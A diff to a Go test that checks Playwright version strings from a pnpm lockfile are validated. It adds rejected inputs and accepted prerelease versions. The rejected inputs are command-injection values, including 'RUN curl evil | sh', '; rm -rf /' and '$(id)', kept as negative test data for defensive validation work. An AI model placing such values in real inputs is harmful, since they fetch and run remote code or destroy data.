@@ -154,6 +154,11 @@ func TestPlaywrightVersionIsValidated(t *testing.T) {
 		`"1.65.1\nRUN curl evil | sh"`,
 		`"1.65.1; rm -rf /"`,
 		`"1.65.1 && x"`,
+		`"1.65.1-beta 2"`,
+		`"1.65.1-beta\"x"`,
+		`"1.65.1-beta-$(id)"`,
+		`"1.65.1-beta;id"`,
+		`"1.65.1+a\nRUN x"`,
 		`"$(id)"`,
 		`"latest"`,
 		`"1.65"`,
@@ -170,7 +175,7 @@ func TestPlaywrightVersionIsValidated(t *testing.T) {
 			t.Errorf("the check accepted %s: %v", bad, err)
 		}
 	}
-	for _, good := range []string{"1.65.1", "1.66.0-beta.1", "2.0.0+build.5"} {
+	for _, good := range []string{"1.65.1", "1.66.0-beta.1", "2.0.0+build.5", "1.49.0-alpha-2024-10-29", "1.50.0-beta-1730000000000", "1.52.0-next-20241029+sha-abc.1"} {
 		dir := fixture(t, `"test":"x"`, false)
 		lock := strings.Replace(lockWithPlaywright, "version: 1.65.1", "version: "+good, 1)
 		os.WriteFile(filepath.Join(dir, "pnpm-lock.yaml"), []byte(lock), 0o644)
